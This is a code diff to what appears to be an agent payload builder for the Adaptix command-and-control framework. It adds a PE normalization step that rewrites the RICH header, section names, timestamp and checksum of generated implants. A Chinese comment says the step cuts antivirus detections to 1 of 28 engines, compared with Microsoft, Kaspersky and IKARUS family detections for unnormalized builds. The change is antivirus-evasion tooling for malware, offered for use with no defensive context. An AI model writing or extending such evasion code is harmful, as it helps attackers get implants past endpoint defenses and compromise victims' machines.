@@ -1012,6 +1012,24 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 	} else {
 		Payload = buildContent
 	}
+
+	/* PE 归一化（RICH header / 段名 / 随机时间戳 / 重算校验和），等价于 tools/pe_normalize.py。
+	   沙盒对照：同一份 clang 产物，归一化过的 1/28（只剩 Baidu 通用启发式），
+	   没归一化的（clang 直出、无 RICH）MSE / 卡巴 / IKARUS 的家族检出会回来。
+	   只改 PE 头与段名，不动代码；非 PE（如 Shellcode 的 .bin）自动跳过。 */
+	if normalized := peNormalize(Payload, time.Now().UnixNano()); len(normalized) == len(Payload) {
+		changed := false
+		for i := 0; i < 64 && i < len(Payload); i++ {
+			if normalized[i] != Payload[i] {
+				changed = true
+				break
+			}
+		}
+		Payload = normalized
+		if changed {
+			_ = Ts.TsAgentBuildLog(profile.BuilderId, adaptix.BUILD_LOG_INFO, "PE normalized: RICH + sections + timestamp + checksum")
+		}
+	}
 	_ = Ts.TsAgentBuildLog(profile.BuilderId, adaptix.BUILD_LOG_INFO, fmt.Sprintf("Payload size: %d bytes", len(Payload)))
 
 	/// END CODE HERE
